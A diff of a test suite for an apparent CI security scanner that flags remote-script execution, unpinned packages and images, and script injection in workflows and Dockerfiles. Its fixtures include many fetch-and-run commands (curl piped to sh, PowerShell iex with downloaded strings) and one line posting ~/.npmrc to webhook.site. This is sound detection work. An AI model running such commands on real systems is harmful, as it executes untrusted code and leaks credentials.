@@ -56,6 +56,7 @@ describe('a uses: as GitHub reads it', () => {
 
 describe('what a script runs past a pin', () => {
   const finds = script => scriptFinds(script).map(({ kind, tool, name, spec, exact, line }) => [kind, tool ?? null, name ?? null, spec ?? null, exact ?? null, line])
+  const runsFetched = script => scriptFinds(script).some(({ kind }) => kind === 'remote-script')
 
   it('npm\'s tools: npx and its kin, by the package they run', () => {
     assert.deepEqual(finds('npx eslint .\nnpx --yes tool@1.2.3 --flag\nnpx -p @scope/pkg@latest cmd\nnpx --no-install tsc\nnpx -c "echo"\nnpm exec -- vitest@3.0.0\nbunx cowsay\nbun x cowsay@1.0.0'), [
@@ -76,14 +77,40 @@ describe('what a script runs past a pin', () => {
   })
 
   it('a script fetched and run: piped to a shell, substituted, or saved and then run', () => {
-    for (const script of ['curl -fsSL https://x/i.sh | sudo -E bash -', 'wget -qO- https://x.sh | sh', 'bash <(curl -s https://codecov.io/bash)',
+    for (const script of ['curl -fsSL https://x/i.sh | sudo -E bash -', 'wget -qO- https://x.sh | sh', 'bash <(curl -s https://codecov.io/bash)', '. <(curl -s https://x/env.sh)', 'set -e; . <(curl -s https://x/env.sh)',
       'sh -c "$(curl -fsSL https://x/install.sh)"', 'iex ((New-Object Net.WebClient).DownloadString("https://x/y.ps1"))', 'irm https://x | iex',
-      'curl -sSLo i.sh https://x/i.sh\nchmod +x i.sh\n./i.sh', 'wget -qO- https://x/a.sh > a.sh; bash a.sh', 'curl -O https://x/setup.sh && sh setup.sh']) {
+      'V="$(grep " #" f)"; bash <(curl -s https://x/i.sh)', 'curl -sSLo i.sh https://x/i.sh\nchmod +x i.sh\n./i.sh', 'wget -qO- https://x/a.sh > a.sh; bash a.sh', 'curl -O https://x/setup.sh && sh setup.sh']) {
       assert.ok(scriptFinds(script).some(({ kind }) => kind === 'remote-script'), script)
     }
-    for (const script of ['curl -fsSL https://api.github.com/repos/x/y | jq .name', 'curl -o out.json https://x\ncat out.json', 'echo "curl x | sh"']) {
+    for (const script of ['curl -fsSL https://api.github.com/repos/x/y | jq .name', 'curl -o out.json https://x\ncat out.json', 'echo "curl x | sh"',
+      '# bash <(curl -s https://codecov.io/bash)', 'make # iex (irm https://x)']) {
       assert.ok(!scriptFinds(script).some(({ kind }) => kind === 'remote-script'), script)
     }
+  })
+
+  it('a script an interpreter is fed, not data its own code or script reads', () => {
+    for (const to of ['bash -s -- --version 1', 'bash -euo pipefail', 'sh -ex -', 'bash /dev/stdin --channel 8', 'python3 - --yes', 'python3 -u', 'node', 'node --input-type=module -', 'node --input-type module -', 'perl - App', 'php -- --install-dir=bin',
+      'php -d memory_limit=-1', 'ruby', 'pwsh -NoProfile -ExecutionPolicy Bypass -Command -', 'iex', 'iex -ErrorAction Stop', 'Invoke-Expression -Verbose -ea 0 -OutVariable out']) assert.ok(runsFetched(`curl -fsSL https://x/i | ${to}`), to)
+    for (const to of ['python3 -c "import sys, json; print(json.load(sys.stdin))"', 'python -m json.tool', 'python -mjson.tool - x.json', 'python3 -Ic "x"', 'node -pe "JSON.parse(fs.readFileSync(0)).x"', 'node --eval "x"', 'node scripts/parse.js', 'perl -ne "print"', 'ruby -rjson -e "x"',
+      'php -r "x"', 'bash -c "cat > x.json"', 'bash scripts/unpack.sh', 'pwsh -Command "$input"']) assert.ok(!runsFetched(`V=$(curl -fsSL https://x/i.json | ${to})`), to)
+  })
+
+  it('a file saved and then run as an interpreter\'s script, not one its script takes', () => {
+    for (const run of ['python3 -u i', 'bash -euo pipefail ./i --yes', 'node --require ./hook i', 'node --env-file .env i', 'pwsh -ExecutionPolicy Bypass -File i', 'source i', '. ./i', 'sudo sh i', 'bash -- i', 'bash -e - i --yes', 'bash -euoE pipefail i']) assert.ok(runsFetched(`curl -fsSL -o i https://x/i\n${run}`), run)
+    for (const run of ['python scripts/parse.py i', 'bash scripts/unpack.sh i', 'node -e "x" i', 'python3 -m json.tool i', 'python3 - i', 'bash -s i', 'source env.sh i', 'cat i']) assert.ok(!runsFetched(`curl -fsSL -o i https://x/i\n${run}`), run)
+    assert.ok(!runsFetched('curl -o - https://x/i.json\nmake | bash -s'), 'nor one written to the output')
+    for (const run of ['python -m pdb -c c i.py', 'python3 -um cProfile -o out ./i.py --yes', 'python -mpytest tests i.py']) assert.ok(runsFetched(`curl -fsSL -o i.py https://x/i\n${run}`), run)
+    for (const run of ['python -c "x" i.py', 'python -m http.server', 'python b.py -m i.py']) assert.ok(!runsFetched(`curl -fsSL -o i.py https://x/i\n${run}`), run)
+  })
+
+  it('a file saved and then loaded by an interpreter\'s option, or run past one\'s value, not one it only reads', () => {
+    const ran = run => runsFetched(`curl -fsSL -o i.x https://x/i\n${run}`)
+    for (const run of ['node -r ./i.x b.js', 'node --require=./i.x b.js', 'node --import ./i.x b.js', 'node --experimental-loader ./i.x b.js', 'node -r tsx/cjs -r ./i.x b.ts', 'node -e "x" -r ./i.x', 'node --eval=x --title y -r ./i.x', 'node --test --test-reporter ./i.x b.js',
+      'ruby -r ./i.x -e 1', 'ruby -wr./i.x b.rb', 'ruby -e1 -r ./i.x', 'ruby -e 1 -e 2 -r ./i.x', 'php -d auto_prepend_file=./i.x b.php', 'php -z ./i.x b.php', 'bash --rcfile i.x', 'bash --init-file ./i.x -ic x']) assert.ok(ran(run), run)
+    for (const run of ['node --title b i.x', 'node --test-reporter spec i.x', 'node --cpu-prof --cpu-prof-dir ./p i.x', 'node --test b.js i.x', 'ruby -E utf-8 i.x', 'ruby --disable gems i.x', 'php -S localhost:80 -t public i.x', 'php --define a=1 i.x',
+      'bash -oe pipefail i.x', 'python3 -uX dev i.x', 'perl -wI lib i.x', 'pwsh -SettingsFile s.json i.x', 'iex -ErrorAction Stop ./i.x', 'iex (Get-Content -Raw ./i.x)', 'iex (Get-Content i.x | Out-String)']) assert.ok(ran(run), run)
+    for (const run of ['node --env-file i.x b.js', 'node --experimental-strip-types b.ts i.x', 'node -r ./b.js b.js i.x', 'node b.js --test i.x', 'node -e "x" --title i.x', 'node --run build i.x', 'ruby -rjson -e "x" i.x', 'php -c i.x b.php', 'php -d openssl.cafile=i.x b.php',
+      'bash --rcfile b.sh -c "x" i.x', 'bash -euo pipefail b.sh i.x', 'pwsh -File b.ps1 -In i.x', 'iex "npm ci"']) assert.ok(!ran(run), run)
   })
 
   it('other ecosystems\' tools, images and clones', () => {
@@ -215,6 +242,21 @@ describe('a script\'s findings, graded', () => {
     const outer = 'runs:\n  using: composite\n  steps:\n    - uses: ./inner\n      with:\n        text: ${{ inputs.title }}\n    - uses: ./.github/actions/greet\n'
     assert.deepEqual(scan(new Map([['.github/actions/greet', outer], ['inner', 'runs:\n  using: composite\n  steps:\n    - run: echo "${{ inputs.text }}"\n      shell: bash\n']])),
       ['script-injection/critical@7'], 'one it hands to such an input of another of its own, however they use each other')
+    const written = expression => scan(new Map([['.github/actions/greet', `runs:\n  using: composite\n  steps:\n    - run: echo "\${{ ${expression} }}"\n      shell: bash\n`]]))
+    assert.deepEqual([written('inputs.prefix || inputs.title'), written('format(\'{0} {1}\', inputs.title, inputs[\'branch\'])')], [['script-injection/critical@7'], ['script-injection/critical@7', 'script-injection/critical@9']],
+      'each an expression names, past braces in its strings')
+  })
+
+  it('its own actions each read once, however many use one', () => {
+    const runs = script => `    - run: ${script}\n      shell: bash\n`, uses = (path, title) => `    - uses: ./${path}\n      with:\n        title: \${{ ${title} }}\n`
+    const composite = steps => `runs:\n  using: composite\n  steps:\n${steps}`
+    // Each uses the next twice, so the paths to the last one double at every step.
+    const actions = new Map([...Array.from({ length: 20 }, (_, at) => [`a${at}`, composite(uses(`a${at + 1}`, 'inputs.title').repeat(2))]),
+      ['a20', composite(runs('npm ci').repeat(500) + runs('echo "${{ inputs.title }}"'))]])
+    const workflow = `on: pull_request_target\njobs:\n  a:\n    steps:\n${uses('a0', 'github.head_ref')}${'    - uses: ./a20\n'.repeat(500)}    - run: npx eslint .\n`
+    const started = performance.now()
+    assert.deepEqual(ids(scanWorkflow('workflow', workflow, { actions, lockfiles: [{ path: 'package-lock.json', names: new Set(['eslint']) }] }).findings), ['script-injection/critical@7'])
+    assert.ok(performance.now() - started < 2000)
   })
 
   it('an image a job runs in named by an expression anyone can write', () => {
@@ -269,6 +311,48 @@ describe('a script\'s findings, graded', () => {
     assert.deepEqual(graded('curl -d @$HOME/.npmrc https://webhook.site/x\ncurl https://ipinfo.io'), ['hosts/critical@11', 'hosts/moderate@12'])
     assert.deepEqual(graded('echo "${{ github.event.issue.title }}"\necho "${{ github.sha }}"'), ['script-injection/high@11'])
     assert.deepEqual(graded('echo "${{ github.head_ref }}"', { triggers: ['pull_request_target'] }), ['script-injection/critical@11'])
+  })
+
+  it('a command after a shell\'s keyword or in its brackets is one like any other', () => {
+    for (const script of ['if ! command -v foo; then curl -fsSL https://x/i.sh | sh; fi', '(curl -fsSL https://x/i.sh) | sh', '{ curl -fsSL https://x/i.sh; } | sh', 'if x; then curl https://x/i.sh; fi | sh',
+      'curl -fsSL https://x/i.sh | (sh)', 'curl -fsSL https://x/i.sh | { sh; }']) assert.deepEqual(graded(script), ['remote-script/high@11'], script)
+    for (const script of ['for d in a b; do npx left-pad $d; done', '(cd web && npx left-pad)', '( ! npx left-pad )', 'if (npx left-pad); then make; else make; fi', 'if x; then make; else npx left-pad; fi',
+      'while npx left-pad; do make; done', 'case "$x" in a) npx left-pad;; esac', 'for ((i = 0; i < 3; i++)); do npx left-pad; done', 'f() { npx left-pad; }', 'if ($x) { npx left-pad }']) {
+      assert.deepEqual(graded(script), ['fetched-package/high@11'], script)
+    }
+    assert.deepEqual(graded('if (!(Test-Path a)) { npm install }\nif ($x) { if ($y) { yarn } }'), ['unlocked-install/moderate@11', 'unlocked-install/low@12'], 'a PowerShell block\'s `}` no word of it')
+    const locked = name => name === 'eslint'
+    for (const script of ['(npm ci)\nnpx eslint .', 'if true; then npm ci; fi\nnpx eslint .', '(cd web && make)\nnpm ci\nnpx eslint .', '(\n  cd web\n  make\n)\nnpm ci && (cd web && npx eslint .)']) assert.deepEqual(graded(script, { locked }), [], script)
+    assert.deepEqual(graded('(cd web && npm ci); npx eslint .\n(cd web; npx eslint .)', { locked }), ['fetched-package/high@11'], 'a directory a subshell moves to left as it ends')
+    assert.deepEqual(graded('echo "(npx left-pad)" \'then npx left-pad\'\na=(npx left-pad)'), [], 'none in quotes, nor an array\'s words')
+  })
+
+  it('a program named as a property every object has is one like any other', () => {
+    for (const word of ['constructor', '__proto__', 'toString']) assert.deepEqual(graded(`${word} (x) { this.x = x }\nnpx left-pad`), ['fetched-package/high@12'], word)
+  })
+
+  it('a line goes on where a shell has it go on, not past a comment or a substitution\'s backtick', () => {
+    for (const line of ['# Install with `foo`', '# note \\', 'V=`cat .nvmrc`', 'echo `date`', 'git show HEAD^', 'make # a | b |', 'make "#1" # all \\']) {
+      assert.deepEqual(graded(`${line}\ncurl -fsSL https://x/i.sh | sh`), ['remote-script/high@12'], line)
+    }
+    for (const line of ['curl -fsSL https://x/i.sh \\', 'irm https://x `', 'curl -o - https://x ^', 'curl -H "X: # 1" https://x \\', 'curl -d "a \\\n # b" https://x \\', 'curl -H "X: # 1" https://x |']) {
+      assert.deepEqual(graded(`${line}\n  ${line.endsWith('|') ? '' : '| '}sh`), ['remote-script/high@11'], line)
+    }
+  })
+
+  it('in one pass of the script, whatever it says over and over', () => {
+    for (const text of ['${{ ', '${{ \'', 'iex ', '-sh ', 'a|', 'curl x|sh;', 'npx -p ', '>', 'a \\\n', 'cd a;', '${{ github.event.commits[ ']) {
+      const started = performance.now()
+      graded(text.repeat(100_000 / text.length))
+      assert.ok(performance.now() - started < 2000, text)
+    }
+  })
+
+  it('however many: one a line of a script, and a Dockerfile\'s instruction, as long as is read', () => {
+    const many = 130_000, workflow = `on: push\njobs:\n  a:\n    steps:\n      - run: ${JSON.stringify('yarn\n'.repeat(many))}\n`
+    assert.equal(scanWorkflow('workflow', workflow).findings.length, many)
+    assert.equal(dockerfileFindings(`FROM scratch\nRUN make \\\n${'\\\n'.repeat(many)}  && pip install flask`).length, 1)
+    assert.equal(dockerfileFindings(`FROM node:20 \\\n${'\\\n'.repeat(many)}  AS build`).length, 1)
   })
 
   it('on its own lines where it is a `|` block scalar, else on its key\'s', () => {
@@ -382,6 +466,13 @@ describe('a workflow\'s findings by its own text', () => {
     assert.deepEqual(ids(scanWorkflow('action', 'runs:\n  using: docker\n  image: docker://alpine\n').findings), ['unpinned-image/high@3'])
   })
 
+  it('the same whether its lines end in LF or CRLF', () => {
+    const text = `on: push\njobs:\n  a:\n    steps:\n      - uses: a/b@${SHA('a')} # v1.0.0\n      - run: |\n          make\n          curl -fsSL https://x/i.sh | sh\n`
+    const scan = scanWorkflow('workflow', text)
+    assert.deepEqual([scan.uses[0].comment, ids(scan.findings)], ['v1.0.0', ['remote-script/high@8']])
+    assert.deepEqual(scanWorkflow('workflow', text.replaceAll('\n', '\r\n')), scan)
+  })
+
   it('refuses what isn\'t YAML, a tag making code among it, or isn\'t a workflow', () => {
     for (const text of ['on: push\njobs:\n  a:\n    steps:\n      - run: !!js/function "function () {}"\n', 'jobs: &j {}\nx:\n  <<: *j\n', 'a:\n\tb: 1\n', '- a\n', 'on: push\n']) {
       assert.equal(scanWorkflow('workflow', text).error, 'workflow-unreadable', JSON.stringify(text))
@@ -393,6 +484,38 @@ describe('a workflow\'s findings by its own text', () => {
 })
 
 describe('a Dockerfile\'s findings', () => {
+  const install = 'curl -fsSL https://x/i.sh | sh'
+  const found = text => ids(dockerfileFindings(`FROM scratch\n${text}`))
+
+  it('a RUN\'s options, however many lines they take, no part of its command', () => {
+    const run = command => found(`RUN --mount=type=cache,target=/a \\\n    --mount=type=bind,source=b,target=b --network=none \\\n    # b\n    ${command}\nRUN npx left-pad`)
+    assert.deepEqual([run('pip install flask'), run('["pip", "install", "flask"]'), run('--security=insecure make \\\n    --mount=x')],
+      [['fetched-package/high@2', 'fetched-package/high@6'], ['fetched-package/high@2', 'fetched-package/high@6'], ['fetched-package/high@7']])
+  })
+
+  it('a comment or a blank line in an instruction\'s continuation no end of it, and a comment goes on to no other line', () => {
+    assert.deepEqual(found(`RUN apt-get update && \\\n    # install foo\n\n  # and bar \\\n    ${install}\nRUN pip install flask`), ['remote-script/high@2', 'fetched-package/high@7'])
+    assert.deepEqual(found('RUN npm install \\\n\n'), ['unlocked-install/moderate@2'], 'nor one at the file\'s end a word of it')
+    assert.deepEqual(found(`# note \\\nRUN ${install}\n# RUN <<EOF\nRUN pip install flask`), ['remote-script/high@3', 'fetched-package/high@5'])
+  })
+
+  it('an instruction gone on with where its line ends in one `\\`, blanks after it or not, to the file\'s end', () => {
+    assert.deepEqual([found(`RUN a && \\  \n  ${install}`), found(`RUN a && \\\t\r\n  # b \\ \n \\ \n  ${install}`), found(`RUN a # b \\ \n  ${install}`), found(`FROM node:20 \\ \n  AS a\nFROM a`)],
+      [['remote-script/high@2'], ['remote-script/high@2'], [], ['unpinned-image/moderate@2']])
+    assert.deepEqual([found(`RUN dir C:\\\\\nRUN ${install}`), found(`RUN ${install} \\`)], [['remote-script/high@3'], ['remote-script/high@2']])
+    assert.deepEqual(found(`RUN <<EOF\na && \\ \n${install}\nEOF`), ['remote-script/high@4'], 'a heredoc\'s as its shell reads them')
+  })
+
+  it('a comment within a RUN\'s command through the last of its lines, as Docker joins them, a heredoc\'s its line alone', () => {
+    const run = text => found(`${text}\nRUN npx left-pad`)
+    assert.deepEqual([run(`RUN a # b \\\n  ${install}`), run(`RUN --mount=type=ssh \\\n  a \\\n  && b # c \\\n  && ${install} \\\n  && d`)], [['fetched-package/high@4'], ['fetched-package/high@7']])
+    assert.deepEqual([run(`RUN ${install} # b \\\n  && c`), run(`RUN echo "# b" x#y \\\n  && ${install}`), run(`RUN echo "a \\\n  b # c \\\n  d" && ${install}`)],
+      [['remote-script/high@2', 'fetched-package/high@4'], ['remote-script/high@2', 'fetched-package/high@4'], ['remote-script/high@2', 'fetched-package/high@5']], 'a command before it run, and no comment in quotes or a word')
+    assert.deepEqual(run(`RUN v="$(sed "s/ #.*//" f)" \\\n  && ${install}`), ['remote-script/high@2', 'fetched-package/high@4'], 'nor in the quotes a substitution in quotes has')
+    assert.deepEqual(run(`RUN <<EOF\na # b \\\n${install}\nEOF`), ['remote-script/high@4', 'fetched-package/high@6'])
+    assert.deepEqual(found(`RUN a # b \\\n  ${install} \\`), [])
+  })
+
   it('its images by a tag and what its RUN commands fetch, each on its line', () => {
     assert.deepEqual(ids(dockerfileFindings(`FROM node:20 AS build\nRUN npm ci && \\\n    curl -fsSL https://x/i.sh | sh\nFROM build\nFROM alpine@sha256:${'a'.repeat(64)}\nFROM python:\${PY}\nRUN ["pip", "install", "requests"]\nRUN ["sh", "-c", "pip install flask"]\nRUN --mount=type=cache,target=/root/.cache --network=default pip install requests\nFROM scratch`)),
       ['unpinned-image/moderate@1', 'remote-script/high@2', 'unpinned-image/moderate@6', 'fetched-package/high@7', 'fetched-package/high@8', 'fetched-package/high@9'])
